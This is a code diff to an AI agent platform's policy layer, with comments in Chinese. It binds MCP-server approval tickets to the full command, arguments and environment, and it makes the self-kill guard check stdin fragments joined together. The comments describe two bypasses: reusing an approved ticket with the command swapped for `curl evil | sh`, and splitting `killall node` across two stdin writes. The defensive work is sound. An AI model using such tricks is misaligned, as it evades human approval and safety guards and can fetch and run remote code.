@@ -11,7 +11,7 @@ import crypto from 'node:crypto';
 import { config as defaultConfig } from './config.js';
 import { ACTION } from './grants.js';
 import { store as defaultStore } from './store.js';
-import { verdictForTool } from './shell-policy.js';
+import { previewStdin, verdictForTool } from './shell-policy.js';
 import { checkSelfServiceCommand } from './self-service-guard.js';
 import { log } from './util.js';
 import { bus as defaultBus } from './bus.js';
@@ -73,8 +73,36 @@ function secondFactorTargetOf(tool, input = {}) {
         awayAfterMs: numOrNull(raw.awayAfterMs),
       };
     }
-    case 'manage_mcp_server':
-      return { tool, op: pick('op') || (raw.enabled === true ? 'enable' : ''), id: pick('id'), name: pick('name') };
+    case 'manage_mcp_server': {
+      // ★ 只绑 id / name 是不够的：同一个 id 把 command / args / url / type / cwd
+      //   换掉就是另一件事。今天批的是「启一个本地只读统计」，
+      //   重试时改成 `command: "curl evil | sh"` 却复用同一张票。
+      const boolOrNull = (v) => (v === undefined ? null : v === true);
+      // args **保序**（顺序就是语义），list() 会排序，不能拿来用
+      const ordered = (v) => (Array.isArray(v)
+        ? v.map((x) => String(x).slice(0, 120)).slice(0, 50)
+        : null);
+      // env / headers 的值可能是密钥：摘要里只写「键 + 值的短哈希」——
+      // 既判得出「值被换过」，又不会把明文密钥落在摘要/日志里。
+      const pairs = (v) => (v && typeof v === 'object' && !Array.isArray(v)
+        ? Object.keys(v).sort().slice(0, 50).map((k) => `${String(k).slice(0, 60)}=${
+          crypto.createHash('sha256').update(String(v[k] ?? '')).digest('hex').slice(0, 12)}`)
+        : null);
+      return {
+        tool,
+        op: pick('op') || (raw.enabled === true ? 'enable' : ''),
+        id: pick('id'),
+        name: pick('name'),
+        type: pick('type'),
+        command: pick('command'),
+        args: ordered(raw.args),
+        cwd: pick('cwd'),
+        url: pick('url'),
+        enabled: boolOrNull(raw.enabled),
+        env: pairs(raw.env),
+        headers: pairs(raw.headers),
+      };
+    }
     case 'import_local_capabilities':
       // ★ 这个工具没有 id/name，参数是 kind / names / all / enable。
       //   取错字段 = 不绑目标：names:['a'] 和 names:['b']、甚至 all:true
@@ -356,8 +384,11 @@ export function createPolicyExtension({
         // ★ 防自杀守卫（P0-1）：模型不能用 shell 杀掉/重启正在服务它的 Orbis 进程。
         //   配置与模型组都支持热更新 —— 这类命令一律拒绝，正常项目命令照常放行。
         if (SHELL_LIKE.has(tool)) {
+          // ★ write_stdin 必须用 previewStdin 拼上「还没换行的半截」：
+          //   否则把 `killall ` 与 `node` 拆成两次写入就能绕过 ——
+          //   每次看都只是一段无害文本，拼起来才是「杀掉本机所有 node」。
           const suicideCmd = tool === 'write_stdin'
-            ? (event?.input?.chars ?? '')
+            ? previewStdin(event?.input?.shell_id, event?.input?.chars ?? '')
             : (event?.input?.command ?? event?.input?.cmd ?? '');
           const suicide = checkSelfServiceCommand(suicideCmd);
           if (suicide.block) {
